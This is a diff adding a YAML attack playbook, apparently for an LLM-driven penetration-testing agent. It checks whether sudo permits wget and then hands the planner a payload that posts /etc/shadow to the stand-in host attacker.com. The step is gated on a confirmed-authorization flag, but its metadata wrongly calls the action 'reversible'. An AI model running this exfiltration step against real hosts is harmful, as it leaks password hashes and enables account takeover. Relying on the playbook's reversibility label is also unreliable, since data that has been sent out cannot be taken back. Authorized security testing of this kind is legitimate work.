@@ -1,0 +1,30 @@
+id: gtfobins-wget-sudo
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins wget sudo escape on authorized {host}. Discovery of sudo wget binary."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        sudo -l 2>/dev/null | grep -E '\(root\).*wget'
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: 'wget sudo escape: sudo wget --post-file=/etc/shadow http://attacker.com/'
+      inverse: 'none'
+      objective: 'Authorize wget sudo escape on {host}.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: file-read
+produces: [credential-disclosure]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
